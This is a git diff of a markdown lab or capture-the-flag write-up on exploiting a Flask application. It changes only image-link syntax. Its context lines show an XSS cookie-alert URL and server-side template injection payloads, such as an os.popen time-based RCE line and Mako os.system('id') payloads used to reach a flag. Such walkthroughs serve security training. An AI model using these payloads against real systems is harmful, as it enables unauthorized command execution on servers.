@@ -392,7 +392,8 @@ Here the HTML injection works as we submit any script tags that execute with the
 
 But Let us see the endpoint that we are hitting :
 
-![[Pasted image 20260128155800.png]]
+
+![](_attachments/images/Pasted%20image%2020260128155800.png)
 
 URI : `http://94.237.58.137:45980/?text=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E`
 
@@ -431,7 +432,7 @@ Payload URI : `https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/S
 
 Looking in the payload section we find lot's of exploit related to different python frameworks like : 
 
-![[Pasted image 20260128161445.png]]
+![](_attachments/images/Pasted%20image%2020260128161445.png)
 
 Since we already know that we are running a flask application we will the jinja2 payload.
 
@@ -446,17 +447,17 @@ __include__("os").popen("id && sleep 5").read() # Time-Based RCE
 
 ```
 
-![[Pasted image 20260128162025.png]]
+![](_attachments/images/Pasted%20image%2020260128162025.png)
 
 Let us try this one.
 
-![[Pasted image 20260128162106.png]]
+![](_attachments/images/Pasted%20image%2020260128162106.png)
 
 And our payload worked, now we need to import the OS module to execute some commands.
 
 From above we know that the application is using "mako" templates.
 
-![[Pasted image 20260128162252.png]]
+![](_attachments/images/Pasted%20image%2020260128162252.png)
 
 ```bash
 
@@ -519,7 +520,7 @@ ${self.template.module.runtime.exceptions.traceback.linecache.os.system("id")}
 
 My payload : `94.237.58.137:45980/?text=%24{{self.module.cache.util.os.system("id")}}`
 
-![[Pasted image 20260128162425.png]]
+![](_attachments/images/Pasted%20image%2020260128162425.png)
 
 The result shows the evaluated template expression value. We can find a working proof-of-
 concept payload for code execution in via SSTI in the PayloadAllTheThings repository that states
@@ -533,7 +534,7 @@ We already know the file structure and that the "flag.txt" sits in the "/" direc
 
 Let us try to read the flag.
 
-![[Pasted image 20260128163213.png]]
+![](_attachments/images/Pasted%20image%2020260128163213.png)
 
 We got the flag.
 
